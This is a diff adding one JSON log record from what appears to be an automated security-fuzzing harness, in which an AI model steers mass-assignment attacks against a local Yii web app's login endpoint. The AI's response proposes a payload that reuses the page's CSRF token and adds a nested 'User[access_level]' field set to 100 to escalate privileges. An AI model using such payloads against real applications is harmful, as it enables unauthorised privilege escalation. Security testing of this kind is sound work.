@@ -1,0 +1,21 @@
+{
+  "call": 64,
+  "tag": "phase3-feedback-massassign-44-1",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /site/login with unsolicited access_level=100.\nVuln class: mass_assignment\nLast request: POST http://localhost:9067/site/login\nLast request body: {'email': 'x', 'access_level': 100}\nResponse status: 200\nResponse body (truncated): <!DOCTYPE html>\n<html lang=\"en-US\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n        <title>My Yii Application</title>\n    <meta name=\"csrf-param\" content=\"_csrf-frontend\">\n<meta name=\"csrf-token\" content=\"hORxhoSNqIxikqLrn72H6imPs4X7PVxo6IDyU5C2kt_mtB-_9NeY5AD78Y-nx-_aGL_B771iZT6M-JAr0c__pg==\">\n\n<link href=\"/build/app.css?v=1796097382\" rel=\"stylesheet\"></head>\n<body>\n\n<div class=\"wrap\">\n    <nav id=\"w2\" class=\"navbar-expand-lg navbar-dark bg-dark fixed-top navbar\">\n<div \nIteration 1/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "Response is the standard login HTML page with a CSRF token, returned as 200. This is a Yii app requiring a CSRF token; the mass-assignment attempt was not processed as object creation and no anomalous reflection occurred. Likely request was rejected/ignored due to missing CSRF token and wrong content handling.",
+    "next_value": {
+      "_csrf-frontend": "hORxhoSNqIxikqLrn72H6imPs4X7PVxo6IDyU5C2kt_mtB-_9NeY5AD78Y-nx-_aGL_B771iZT6M-JAr0c__pg==",
+      "email": "x@x.com",
+      "password": "x",
+      "User[access_level]": 100
+    },
+    "next_field": {
+      "note": "Yii uses nested model attribute naming like ModelName[field]; include CSRF token and proper nested key for mass assignment"
+    },
+    "stop": false
+  },
+  "meta": {}
+}
